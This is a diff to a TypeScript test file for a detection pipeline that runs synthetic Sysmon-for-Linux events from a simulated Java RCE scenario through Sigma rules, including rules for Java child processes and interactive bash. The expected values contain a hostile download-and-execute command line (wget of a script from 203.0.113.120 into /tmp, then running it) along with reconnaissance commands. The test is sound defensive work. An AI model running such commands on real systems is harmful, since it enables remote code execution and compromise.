@@ -4,7 +4,8 @@
  * background raises no alert at any level, small and full. The same Sysmon events read as
  * the syslog lines rsyslog would write (`sysmon_linux`) raise the same rules. And the
  * processes the JVM starts do not fire SigmaHQ's rule for children of Java, because Sysmon
- * for Linux logs them without their parent (microsoft/SysmonForLinux#253).
+ * for Linux logs them without their parent (microsoft/SysmonForLinux#253). Of the parents it
+ * does know Sysmon logs one word, and the pipeline completes them (S15b), so it does here.
  */
 import { join } from 'node:path';
 import type { NormalizedEvent } from '@centinela/shared';
@@ -13,8 +14,9 @@ import { generate, type GeneratedLine } from '../../../loggen/src/index.js';
 import { createDetector, loadRuleSet } from '../../src/detection/index.js';
 import { journaldParser } from '../../src/parsers/journald.js';
 import { sysmonLinuxParser } from '../../src/parsers/sysmon-linux/index.js';
-import type { Parser } from '../../src/pipeline/types.js';
 import { repoRoot } from '../../src/paths.js';
+import { createParentCommandLines } from '../../src/pipeline/parent-command-lines.js';
+import type { Parser } from '../../src/pipeline/types.js';
 
 const rulesDir = join(repoRoot, 'rules');
 const RECEIVED_AT = new Date('2026-10-26T00:00:00Z');
@@ -30,6 +32,8 @@ const ruleNames = new Map(
   ]),
 );
 const JAVA_RULE = 'proc_creation_lnx_susp_java_children';
+/** It reads `bash -i` in the command line of the parent. */
+const BASH_RULE = 'proc_creation_lnx_susp_interactive_bash';
 
 function toEvent(parser: Parser, text: string, index: number): NormalizedEvent {
   const parsed = parser.parse(text, {
@@ -53,9 +57,13 @@ interface Hit {
   level: string;
 }
 
-/** Events in time order through a fresh detector; every rule each one fires. */
-function detect(items: Array<{ line: GeneratedLine; event: NormalizedEvent }>): Hit[] {
+/** Events in time order, completed and through a fresh detector; every rule each one fires. */
+async function detect(
+  items: Array<{ line: GeneratedLine; event: NormalizedEvent }>,
+  { asLogged = false } = {},
+): Promise<Hit[]> {
   const sorted = [...items].sort((a, b) => Date.parse(a.event.ts) - Date.parse(b.event.ts));
+  if (!asLogged) await createParentCommandLines().complete(sorted.map(({ event }) => event));
   const detector = createDetector({ rulesDir });
   return sorted.flatMap(({ line, event }) =>
     detector.process(event).map((candidate) => ({
@@ -67,7 +75,7 @@ function detect(items: Array<{ line: GeneratedLine; event: NormalizedEvent }>): 
   );
 }
 
-function appRun(small: boolean) {
+async function appRun(small: boolean) {
   const result = generate({
     seed: 42,
     days: 3,
@@ -75,15 +83,17 @@ function appRun(small: boolean) {
     small,
   });
   const lines = result.lines.filter((l) => l.host === 'app-01');
-  const items = lines.map((line, i) => ({ line, event: toEvent(journaldParser, line.text, i) }));
-  return { result, lines, items, hits: detect(items) };
+  const read = () =>
+    lines.map((line, i) => ({ line, event: toEvent(journaldParser, line.text, i) }));
+  const items = read();
+  return { result, lines, read, items, hits: await detect(items) };
 }
 
 describe.each([
   ['small', true],
   ['default 3-day', false],
-])('app-01, %s sample, through the journald parser and the detector', (_label, small) => {
-  const run = appRun(small);
+])('app-01, %s sample, through the journald parser and the detector', async (_label, small) => {
+  const run = await appRun(small);
 
   it('raises every expected rule of java-app-rce on its own events', () => {
     const truth = run.result.groundTruth.scenarios.find((s) => s.id === 'java-app-rce');
@@ -104,8 +114,8 @@ describe.each([
   });
 });
 
-describe('app-01: what the processes the JVM starts look like to the rules', () => {
-  const run = appRun(true);
+describe('app-01: what the processes the JVM starts look like to the rules', async () => {
+  const run = await appRun(true);
   const fromJvm = run.items.filter(
     ({ line, event }) =>
       line.scenario === 'java-app-rce' &&
@@ -116,9 +126,7 @@ describe('app-01: what the processes the JVM starts look like to the rules', () 
   it('logs them with their parent fields empty, as Sysmon for Linux does', () => {
     expect(fromJvm.map(({ event }) => event.fields.CommandLine)).toEqual([
       '/bin/sh -c id',
-      'id',
       '/bin/sh -c /usr/bin/wget -q -O /tmp/.inv-cache http://203.0.113.120/k.sh; sh /tmp/.inv-cache',
-      'sh /tmp/.inv-cache',
     ]);
     for (const { event } of fromJvm) {
       expect(event.fields).toMatchObject({ ParentImage: '-', ParentCommandLine: '-' });
@@ -126,7 +134,7 @@ describe('app-01: what the processes the JVM starts look like to the rules', () 
     }
   });
 
-  it('so the rule for children of Java fires on none of them, though it would on a resolved parent', () => {
+  it('so the rule for children of Java fires on none of them, though it would on a resolved parent', async () => {
     expect(run.hits.filter((h) => h.rule === JAVA_RULE)).toEqual([]);
     const resolved = fromJvm.map(({ line, event }) => ({
       line,
@@ -139,22 +147,33 @@ describe('app-01: what the processes the JVM starts look like to the rules', () 
         },
       },
     }));
-    // The two shells the request threads start; `id` and `sh /tmp/...` name no shell or
-    // downloader the rule looks for.
-    expect(
-      detect(resolved)
-        .filter((h) => h.rule === JAVA_RULE)
-        .map((h) => h.event.fields.CommandLine),
-    ).toEqual([
-      '/bin/sh -c id',
-      '/bin/sh -c /usr/bin/wget -q -O /tmp/.inv-cache http://203.0.113.120/k.sh; sh /tmp/.inv-cache',
-    ]);
+    const hits = await detect(resolved);
+    expect(hits.filter((h) => h.rule === JAVA_RULE).map((h) => h.event.fields.CommandLine)).toEqual(
+      [
+        '/bin/sh -c id',
+        '/bin/sh -c /usr/bin/wget -q -O /tmp/.inv-cache http://203.0.113.120/k.sh; sh /tmp/.inv-cache',
+      ],
+    );
+  });
+});
+
+describe('app-01: what the processes of a shell look like to the rules', async () => {
+  const run = await appRun(true);
+  const fired = (hits: Hit[]) =>
+    hits
+      .filter((h) => h.rule === BASH_RULE)
+      .map((h) => [h.event.fields.CommandLine, h.event.fields.ParentCommandLine]);
+
+  it('they say what the shell was told to do, which Sysmon leaves out (S15b)', async () => {
+    expect(fired(run.hits)).toEqual([['whoami', 'bash -i']]);
+    // As Sysmon logged it, the parent is `bash` and the attack passes as anybody's shell.
+    expect(fired(await detect(run.read(), { asLogged: true }))).toEqual([]);
   });
 });
 
 describe('app-01: the same Sysmon events as syslog lines', () => {
-  it('raise the same rules through the sysmon_linux parser as through journald', () => {
-    const run = appRun(true);
+  it('raise the same rules through the sysmon_linux parser as through journald', async () => {
+    const run = await appRun(true);
     const sysmon = run.lines.filter(
       (l) => (JSON.parse(l.text) as Record<string, string>).SYSLOG_IDENTIFIER === 'sysmon',
     );
@@ -170,8 +189,8 @@ describe('app-01: the same Sysmon events as syslog lines', () => {
       event: toEvent(journaldParser, line.text, i),
     }));
     const fired = (hits: Hit[]) => hits.map((h) => `${h.event.ts} ${h.rule}`);
-    const fromSyslog = fired(detect(asSyslog));
+    const fromSyslog = fired(await detect(asSyslog));
     expect(fromSyslog.length).toBeGreaterThan(5);
-    expect(fromSyslog).toEqual(fired(detect(asJournal)));
+    expect(fromSyslog).toEqual(fired(await detect(asJournal)));
   });
 });
